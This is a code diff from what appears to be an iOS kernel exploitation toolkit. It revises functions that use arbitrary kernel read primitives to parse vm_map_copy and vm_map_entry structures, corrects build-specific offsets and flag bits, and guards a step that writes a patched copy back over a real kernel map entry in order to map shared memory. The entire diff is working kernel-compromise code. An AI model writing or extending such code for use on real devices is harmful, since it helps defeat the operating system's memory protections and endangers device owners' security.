@@ -271,8 +271,13 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
         mach_vm_deallocate(mach_task_self_, localAddr, roundedSize);
         return shmem;
     }
-    uint64_t nextAddr        = kread64(shmemVMCopyAddr + off_vm_named_entry_size);
-    if (!is_kaddr_valid(nextAddr)) {
+    // First entry of the ENTRY_LIST copy = hdr.links.next. vm_map_copy.hdr
+    // sits at +24 (type/flags/orig_range/offset/size preamble), same numeric
+    // offset as _vm_map.hdr. (Old code read copy+off_vm_named_entry_size,
+    // i.e. hdr.links.prev -- only equal to next for a single-entry list.)
+    uint64_t nextAddr        = kread_access_ptr(shmemVMCopyAddr + off_vm_map_hdr + off_vm_map_entry_links_next);
+    if (!is_kaddr_valid(nextAddr) ||
+        (nextAddr & 0x0000ffffffffffffULL) == ((shmemVMCopyAddr + off_vm_map_hdr) & 0x0000ffffffffffffULL)) {
         printf("[%s:%d] invalid copy entry %#llx\n", __FUNCTION__, __LINE__,
                (unsigned long long)nextAddr);
         mach_port_deallocate(mach_task_self_, memoryObject);
@@ -280,12 +285,15 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
         return shmem;
     }
  
-    struct vm_map_entry entry = {0};
+    // Fields via globals (shipped 12377-gen entry; local struct vm_map_entry
+    // is main-mirror): ctx word u32 at object-4 (vme_ctx_is_sub_map = bit1);
+    // flags word u64 at alias+8 (vme_kernel_object = bit30, arm64e tally).
     // A failed read zero-fills, and zeros pass the submap/kernel-object check
     // below -- then the patched copy would be written back over the real
-    // entry. Bail out unless every read of the entry succeeded.
+    // entry. Bail out unless every read succeeded.
     uint64_t errorsBefore = krw_op_error_count();
-    kreadbuf(nextAddr, &entry, sizeof(struct vm_map_entry));
+    uint32_t entryCtx   = kread32(nextAddr + off_vm_map_entry_vme_object_or_delta - 4);
+    uint64_t entryFlags = kread64(nextAddr + off_vm_map_entry_vme_alias + 8);
     if (krw_op_error_count() != errorsBefore) {
         printf("[%s:%d] copy entry read failed at %#llx — not mapping\n", __FUNCTION__, __LINE__,
                (unsigned long long)nextAddr);
@@ -295,7 +303,7 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
     }
     
  
-    if (entry.vme_kernel_object || entry.is_sub_map) {
+    if (((entryFlags >> 30) & 1) || ((entryCtx >> 1) & 1)) {
         printf("[%s:%d] Entry cannot be a submap or kernel object\n", __FUNCTION__, __LINE__);
         mach_port_deallocate(mach_task_self_, memoryObject);
         mach_vm_deallocate(mach_task_self_, localAddr, roundedSize);
@@ -405,8 +413,12 @@ bool vm_map_entry_info(uint64_t entryAddr, struct VMEntryInfo *out)
     params.vmpp_base_relative = VM_PACKING_IS_BASE_RELATIVE(&params) ? 1 : 0;
     out->start = entry.links.start;
     out->end = entry.links.end;
-    out->isSubmap = (kread32(entryAddr + off_vm_map_entry_vme_object_or_delta - 8) >> 1) & 1; // ctx word precedes object (is_sub_map=bit1)
-    out->protection = (uint32_t)entry.protection;
+    out->isSubmap = (kread32(entryAddr + off_vm_map_entry_vme_object_or_delta - 4) >> 1) & 1; // ctx word (object-4) bit1 = vme_ctx_is_sub_map
+    {
+        uint64_t flagsWord = kread64(entryAddr + off_vm_map_entry_vme_alias + 8);
+        if (krw_op_error_count() != errorsBefore) return false;
+        out->protection = (uint32_t)((flagsWord >> 4) & 0x7); // protection:3 bits4-6 (13432 device: entry27 + Lara vm.h disasm; 12377/main say bit7 -- probe pending)
+    }
     out->offset = VME_OFFSET(kread64(entryAddr + off_vm_map_entry_vme_alias) >> 12);
     out->object = out->isSubmap ? 0 : vm_unpack_pointer((uint64_t)kread32(entryAddr + off_vm_map_entry_vme_object_or_delta), &params);
     if (out->object && !is_kaddr_valid(out->object)) out->object = 0;
